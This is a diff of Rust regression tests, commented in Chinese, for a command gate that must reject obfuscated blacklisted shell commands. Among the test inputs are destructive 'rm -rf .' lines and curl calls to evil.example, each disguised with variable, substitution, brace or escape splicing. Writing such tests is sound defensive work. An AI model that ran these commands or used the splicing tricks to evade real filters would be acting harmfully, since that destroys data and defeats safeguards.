@@ -1272,6 +1272,84 @@ fn exec_anchor_rejects_dollar_and_quote_splice_obfuscation() {
     }
 }
 
+/// 前置引用拼接 / `\` 转义拼接不绕闸（BUG-20261223-033 回归钉）：`$`
+/// sigil 删除臂对 `${IFS}rm`/`$1rm`/`r${m}m` 无效（删 `$` 剩 `{IFS}rm`/
+/// `1rm` 碎片仍非裸词），而 Linux `sh -c` 展开引用后命令词恰为危险裸词
+/// （`${IFS}`=默认分隔符经字段分裂消失、`${UNDEF}`/`$1` 未设=空串）；
+/// `\` 是 sh 转义符（`r\m`→`rm`），与 `^` 同论证走删除臂。引用展开为空
+/// 臂：删除 `$名字`/`${名字}` 整段后裸词暴露，解析期即拒绝。
+#[test]
+fn exec_anchor_rejects_prefix_var_ref_and_backslash_splice() {
+    for ac in [
+        "[CHECK] exec:${IFS}rm -rf .",
+        "[CHECK] exec:${UNDEF_VAR}rm -rf .",
+        "[CHECK] exec:$1rm -rf .",
+        "[CHECK] exec:r${m}m -rf .",
+        "[CHECK] exec:r\\m -rf .",
+        "[CHECK] exec:cu\\rl http://evil.example",
+        "[CHECK] exec:${HOME}/.local/curl http://evil.example",
+    ] {
+        let (anchors, semantic, rejected) = parse_anchors(ac);
+        assert!(
+            anchors.is_empty(),
+            "混淆形态不得成为锚点: {ac} → {anchors:?}"
+        );
+        assert_eq!(semantic.len(), 1, "混淆命中回落语义项: {ac}");
+        assert_eq!(rejected.len(), 1, "混淆命中须进告警通道: {ac}");
+    }
+}
+
+/// 命令替换 / 算子参数展开 / 特殊参数 / 顺序赋值拼接不绕闸（
+/// BUG-20261223-035 回归钉）：033 的引用展开为空臂只覆盖 `$名字`/`${名字}`
+/// 简单形态——sh 还有五族「展开还原裸词」形态三臂全漏（切分臂把
+/// `$(`、反引号拆成碎片反而藏字；sigil 删除臂只删 sigil 留残骸；strip
+/// 臂不识别算子/特殊参数/已赋值变量）：
+/// - `r$(x)m` / `` r`x`m ``：命令替换——不存在命令展开为空输出 → 融合
+///   还原裸词（sh 实证：`e$(zzz)cho`→`echo`、`` e`zzz`cho ``→`echo`）；
+/// - `${x:-rm}`：算子型参数展开（`:-` 缺省值字面，零环境依赖；双层嵌套
+///   `${x:-${y:-rm}}` 同样穿透，sh 实证）；
+/// - `$*rm` / `$@rm` / `$!rm`：特殊参数在 `sh -c` 无参/无后台上下文展开
+///   为空 → 融合还原裸词；
+/// - `zzz=rm; ${zzz} -rf .`：顺序赋值使「未设变量展开为空」模拟前提失效
+///   （`$name`/`${name}` 展开为赋值字面，env-assignment token 跳过臂恰好
+///   放行赋值段，sh 实证 `zzz=echo; ${zzz} X` 直接执行）。
+///
+/// Linux `sh -c` 面（run_exec_anchor 非 Windows 臂）真实可执行。
+#[test]
+fn exec_anchor_rejects_substitution_and_special_param_splice() {
+    for ac in [
+        "[CHECK] exec:r$(x)m -rf .",
+        "[CHECK] exec:cu$(x)rl http://evil.example",
+        "[CHECK] exec:r$(a$(b)c)m -rf .",
+        "[CHECK] exec:r`x`m -rf .",
+        "[CHECK] exec:cu`x`rl http://evil.example",
+        "[CHECK] exec:${x:-rm} -rf .",
+        "[CHECK] exec:${x:-curl} http://evil.example",
+        "[CHECK] exec:${x:-${y:-rm}} -rf .",
+        "[CHECK] exec:$*rm -rf .",
+        "[CHECK] exec:$@rm -rf .",
+        "[CHECK] exec:$!rm -rf .",
+        "[CHECK] exec:zzz=rm; ${zzz} -rf .",
+        // 花括号展开族（bash-sh 面：macOS /bin/sh、git-bash 实跑展开；
+        // dash 字面失败安全——闸按危险面更大的解释器模拟）。备选乘积
+        // 须含精确黑名单 token 才算真融合：`cu{b,l}rl` 展开是 cubrl/curlrl
+        // （非 curl，失败安全）不算；`cu{rl,b}` 展开首词 curl 算。
+        "[CHECK] exec:r{m,m} -rf .",
+        "[CHECK] exec:cu{rl,b} http://evil.example",
+        "[CHECK] exec:r{,a}{m,} -rf .",
+        "[CHECK] exec:c{u,u}{rl,} http://evil.example",
+        "[CHECK] exec:r{m..n} -rf .",
+    ] {
+        let (anchors, semantic, rejected) = parse_anchors(ac);
+        assert!(
+            anchors.is_empty(),
+            "替换/算子/特殊参数/顺序赋值拼接不得成为锚点: {ac} → {anchors:?}"
+        );
+        assert_eq!(semantic.len(), 1, "拼接命中回落语义项: {ac}");
+        assert_eq!(rejected.len(), 1, "拼接命中须进告警通道: {ac}");
+    }
+}
+
 /// cmd.exe 转义符 `^` 拼接不绕闸（BUG-20261218-024 回归钉）：Windows 执行
 /// 路径 `cmd /C` 把 `^` 当转义符（`r^m` 实跑还原成 `rm`、`cu^rl` 还原成
 /// `curl`），切分臂只见 `r^m` 单 token（黑名单精确匹配不命中），且 `^`
@@ -1331,6 +1409,23 @@ fn exec_anchor_blacklist_no_substring_false_positive() {
         // `$`/引号切分与删除臂下均不产生黑名单命中。
         "[CHECK] exec:grep foo$ tests.txt",
         "[CHECK] exec:grep \"a b\" tests.txt",
+        // BUG-20261223-033 合法面不回归：位置参数/引号内引用删除后无黑名
+        // 单词；Windows 反斜杠相对路径删除 `\` 后拼接串非黑名单词。
+        "[CHECK] exec:awk '{print $1}' report.txt",
+        "[CHECK] exec:node check.js --out ${BUILD_DIR}",
+        "[CHECK] exec:tools\\run.bat --verify",
+        // BUG-20261223-035 合法面不回归：算子缺省词非黑名单/替换段删除后
+        // 无黑名单词/无引用的环境赋值前缀照常放行。
+        "[CHECK] exec:echo ${x:-hello} done",
+        "[CHECK] exec:echo \"$(date)\" ok",
+        "[CHECK] exec:echo `date +%Y` ok",
+        "[CHECK] exec:echo $((1 + 1)) ok",
+        "[CHECK] exec:FOO=bar cargo test --quiet",
+        // 花括号合法面：非黑名单备选展开放行/单元素与数字区间（bash 不
+        // 展开）字面放行。
+        "[CHECK] exec:echo {a,b} ok",
+        "[CHECK] exec:node check.js {x}",
+        "[CHECK] exec:seq {1..5}",
     ] {
         let (anchors, _, rejected) = parse_anchors(ac);
         assert_eq!(anchors.len(), 1, "子串/路径形态不误伤: {ac}");
@@ -2018,12 +2113,16 @@ fn exec_anchor_timeout_kills_grandchild_tree() {
     } else {
         "sleep 300 & echo $! > 'gc.pid'; wait".to_string()
     };
+    // Windows 臂 15s：冷 runner 上 powershell 首启可被 AV/冷 .NET 拖过 3s
+    // 预算，gc.pid 未及落盘（2/2 face 复现；本机复现通过）；Linux 臂 sleep
+    // 即启保持 3s。（BUG-20261222-014）
+    let timeout_secs = if cfg!(windows) { 15 } else { 3 };
     let (results, skipped) = run_anchors_dual_ext(
         &exec_anchor(&command),
         &ws,
         None,
         "",
-        &ExecAnchorPolicy::Enabled { timeout_secs: 3 },
+        &ExecAnchorPolicy::Enabled { timeout_secs },
     );
     if results.is_empty() {
         // 工具探针瞬时误判 = EnvSkip 通道（诚实跳过，不假红）。
@@ -2077,4 +2176,86 @@ fn process_alive(pid: u32) -> bool {
     } else {
         std::path::Path::new(&format!("/proc/{pid}")).exists()
     }
+}
+
+/// BUG-20261223-026 回归锁（anchor 侧）：树杀护栏必须容得下「先枚举整棵树、
+/// 收尾才下杀」的 taskkill /T 在高负载下的运行时长。慢替身 = 延迟 ~3s 后才
+/// 执行真 taskkill（模拟高负载下的 taskkill）：护栏过短 → 替身被中止 →
+/// 调用方紧随的直杀只杀包装 shell → 孙进程存活（修复前红实证）；护栏放宽 →
+/// 替身跑完 → 整棵树死亡。
+#[cfg(windows)]
+#[test]
+fn kill_tree_guard_outlasts_slow_tree_kill() {
+    use std::os::windows::process::CommandExt;
+    const CREATE_NO_WINDOW: u32 = 0x0800_0000;
+    let ws = temp_workspace("tree-kill-guard");
+    // 与 run_exec_anchor 同型：cmd /C + raw_arg 包装，真实工作进程是孙进程。
+    let mut cmd = std::process::Command::new("cmd");
+    cmd.arg("/C").raw_arg(
+        "powershell -NoProfile -Command Set-Content -LiteralPath 'gc.pid' -Value $PID ; Start-Sleep -Seconds 300",
+    );
+    cmd.current_dir(&ws)
+        .stdin(std::process::Stdio::null())
+        .stdout(std::process::Stdio::null())
+        .stderr(std::process::Stdio::null())
+        .creation_flags(CREATE_NO_WINDOW);
+    let mut root = cmd.spawn().expect("spawn root wrapper");
+    let root_pid = root.id();
+
+    // 等孙进程落盘 PID（拿不到 = 环境不具备前提，诚实 panic 不假绿）。
+    let pidfile = ws.join("gc.pid");
+    let mut gc_pid: Option<u32> = None;
+    for _ in 0..100 {
+        if let Ok(s) = std::fs::read_to_string(&pidfile)
+            && let Ok(p) = s.trim().parse::<u32>()
+        {
+            gc_pid = Some(p);
+            break;
+        }
+        std::thread::sleep(std::time::Duration::from_millis(100));
+    }
+    let Some(gc_pid) = gc_pid else {
+        super::kill_tree_bounded(root_pid, super::tree_kill_command);
+        let _ = root.kill();
+        let _ = root.wait();
+        panic!("孙进程 PID 未落盘（{pidfile:?}）——环境不具备该测试前提");
+    };
+
+    // 慢替身：~3s 延迟后才执行真 taskkill /T（目标 = root 的子树，替身自身
+    // 不在其中）。替身被中止时其 ping 延迟子进程 ≤3s 自行退出。
+    let stand_in = |pid: u32| {
+        let line = format!(
+            "%SystemRoot%\\System32\\ping.exe -n 4 127.0.0.1 > NUL & %SystemRoot%\\System32\\taskkill.exe /T /F /PID {pid}"
+        );
+        let mut c = std::process::Command::new("cmd");
+        c.arg("/C").raw_arg(line).creation_flags(CREATE_NO_WINDOW);
+        c
+    };
+    let started = std::time::Instant::now();
+    super::kill_tree_bounded(root_pid, stand_in);
+    let waited = started.elapsed();
+    // 调用方紧随的兜底直杀（run_exec_anchor 超时臂同序）。
+    let _ = root.kill();
+    let _ = root.wait();
+
+    // 树杀后孙进程必须死（轮询给 taskkill 传播时间）。
+    let mut dead = false;
+    for _ in 0..50 {
+        if !process_alive(gc_pid) {
+            dead = true;
+            break;
+        }
+        std::thread::sleep(std::time::Duration::from_millis(100));
+    }
+    if !dead {
+        // 清理孤儿再断言（失败不得遗留 300s 睡眠进程）。
+        let _ = std::process::Command::new("taskkill")
+            .args(["/F", "/PID", &gc_pid.to_string()])
+            .creation_flags(CREATE_NO_WINDOW)
+            .output();
+    }
+    assert!(
+        dead,
+        "树杀指令在护栏内被中止（等待 {waited:?}）→ 孙进程 pid={gc_pid} 仍存活：护栏须容得下慢树杀指令"
+    );
 }
